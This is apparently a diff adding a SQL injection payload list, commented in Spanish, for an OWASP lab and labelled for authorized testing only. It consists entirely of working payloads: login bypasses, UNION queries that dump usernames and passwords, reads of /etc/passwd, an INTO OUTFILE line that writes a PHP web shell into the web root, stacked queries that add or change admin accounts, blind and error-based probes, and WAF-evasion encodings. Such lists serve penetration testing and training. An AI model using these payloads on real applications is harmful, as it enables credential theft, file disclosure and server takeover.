@@ -1,0 +1,210 @@
+# SQL Injection Payloads para Laboratorio OWASP
+# Usar solo en entornos de testing autorizados
+
+# ========================================
+# BASIC SQL INJECTION PAYLOADS
+# ========================================
+
+# Boolean-based
+' OR '1'='1
+' OR 1=1--
+' OR 1=1#
+' OR 1=1/*
+admin'--
+admin'#
+admin'/*
+' OR 'x'='x
+' OR 'a'='a
+" OR "1"="1
+" OR 1=1--
+" OR 1=1#
+
+# Union-based
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION SELECT 1,username,password FROM users--
+' UNION SELECT 1,user(),database()--
+' UNION SELECT 1,version(),@@version--
+
+# ========================================
+# MYSQL SPECIFIC PAYLOADS
+# ========================================
+
+# Information gathering
+' UNION SELECT 1,database(),user()--
+' UNION SELECT 1,@@version,@@hostname--
+' UNION SELECT 1,schema_name,NULL FROM information_schema.schemata--
+' UNION SELECT 1,table_name,NULL FROM information_schema.tables--
+' UNION SELECT 1,column_name,data_type FROM information_schema.columns WHERE table_name='users'--
+
+# Data extraction
+' UNION SELECT 1,username,password FROM users--
+' UNION SELECT 1,CONCAT(username,':',password),NULL FROM users--
+' UNION SELECT 1,GROUP_CONCAT(username),GROUP_CONCAT(password) FROM users--
+
+# File operations (requires FILE privilege)
+' UNION SELECT 1,LOAD_FILE('/etc/passwd'),NULL--
+' UNION SELECT 1,LOAD_FILE('C:\\Windows\\System32\\drivers\\etc\\hosts'),NULL--
+
+# Into outfile (requires FILE privilege)
+' UNION SELECT '<?php system($_GET["cmd"]); ?>',NULL,NULL INTO OUTFILE '/var/www/html/shell.php'--
+
+# ========================================
+# POSTGRESQL SPECIFIC PAYLOADS
+# ========================================
+
+# Information gathering
+' UNION SELECT 1,version(),current_database()--
+' UNION SELECT 1,current_user,session_user--
+' UNION SELECT 1,schemaname,NULL FROM pg_tables--
+' UNION SELECT 1,tablename,NULL FROM pg_tables WHERE schemaname='public'--
+' UNION SELECT 1,column_name,data_type FROM information_schema.columns WHERE table_name='users'--
+
+# Data extraction
+' UNION SELECT 1,username,password FROM users--
+' UNION SELECT 1,string_agg(username,','),string_agg(password,',') FROM users--
+
+# PostgreSQL functions
+' UNION SELECT 1,inet_server_addr(),inet_server_port()--
+' UNION SELECT 1,pg_read_file('/etc/passwd'),NULL--
+
+# ========================================
+# BLIND SQL INJECTION PAYLOADS
+# ========================================
+
+# Boolean-based blind
+' AND (SELECT COUNT(*) FROM users)>0--
+' AND (SELECT COUNT(*) FROM users WHERE username='admin')=1--
+' AND (SELECT LENGTH(password) FROM users WHERE username='admin')=32--
+' AND (SELECT ASCII(SUBSTRING(password,1,1)) FROM users WHERE username='admin')>50--
+
+# Time-based blind
+' AND (SELECT SLEEP(5))--
+'; WAITFOR DELAY '00:00:05'--
+' AND (SELECT pg_sleep(5))--
+' AND (SELECT COUNT(*) FROM (SELECT 1 UNION SELECT 2 UNION SELECT SLEEP(5))x)--
+
+# ========================================
+# ERROR-BASED SQL INJECTION
+# ========================================
+
+# MySQL error-based
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+' AND (SELECT * FROM (SELECT COUNT(*),CONCAT((SELECT username FROM users LIMIT 1),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+
+# PostgreSQL error-based
+' AND (SELECT * FROM (SELECT version())x)--
+' AND CAST((SELECT username FROM users LIMIT 1) AS INT)--
+
+# ========================================
+# SECOND ORDER SQL INJECTION
+# ========================================
+
+# Payloads para insertar en campos que luego se usan en consultas
+admin'/*
+test'; INSERT INTO users (username,password) VALUES ('hacker','hacked');--
+test'; UPDATE users SET password='hacked' WHERE username='admin';--
+
+# ========================================
+# NOSQL INJECTION PAYLOADS (para comparación)
+# ========================================
+
+# MongoDB-like
+{"$ne": ""}
+{"$ne": null}
+{"$gt": ""}
+{"$regex": ".*"}
+{"$where": "1==1"}
+
+# ========================================
+# ADVANCED TECHNIQUES
+# ========================================
+
+# Bypassing filters
+' OR 1=1 UNION SELECT * FROM users--
+' OR 1=1 /*!UNION*/ /*!SELECT*/ * FROM users--
+' OR 1=1 /*! UNION */ /*! SELECT */ * FROM users--
+' UNI/**/ON SELECT username,password FROM users--
+' %55%4e%49%4f%4e SELECT username,password FROM users--
+
+# Alternative encoding
+' OR 1=1 UNION SELECT CHAR(117,115,101,114,110,97,109,101),password FROM users--
+' OR 1=1 UNION SELECT 0x757365726e616d65,password FROM users--
+
+# Double URL encoding
+%2527%2520OR%25201%253d1--
+
+# ========================================
+# SPECIFIC APPLICATION CONTEXTS
+# ========================================
+
+# Login bypass
+admin'--
+admin'/*
+' OR '1'='1'--
+' OR 1=1 LIMIT 1--
+admin') OR ('1'='1'--
+admin") OR ("1"="1"--
+
+# Search contexts
+%' OR 1=1--
+search') UNION SELECT username,password,NULL FROM users--
+
+# Numeric contexts
+1 OR 1=1
+1 UNION SELECT username,password FROM users
+1; INSERT INTO users VALUES ('hacker','hacked')
+
+# ========================================
+# WAF BYPASS TECHNIQUES
+# ========================================
+
+# Space bypass
+'OR(1=1)--
+'OR/**/1=1--
+'OR%091=1--
+'OR%0a1=1--
+
+# Keyword bypass
+'UnIoN SeLeCt username,password FROM users--
+'/*!50000UNION*//*!50000SELECT*/username,password FROM users--
+
+# Comment variations
+'OR 1=1--
+'OR 1=1#
+'OR 1=1/**/
+'OR 1=1;%00
+
+# ========================================
+# TESTING DIFFERENT QUOTE CONTEXTS
+# ========================================
+
+# Single quotes
+' OR 1=1--
+
+# Double quotes  
+" OR 1=1--
+
+# No quotes (numeric)
+1 OR 1=1--
+
+# Parentheses
+') OR 1=1--
+") OR 1=1--
+
+# Multiple parameters
+param1=1&param2=' OR 1=1--
+
+# ========================================
+# AUTOMATED TOOL SIGNATURES
+# ========================================
+
+# sqlmap
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1
+1' AND '1'='2
+
+# Note: Estas son firmas que podrían ser detectadas por WAFs
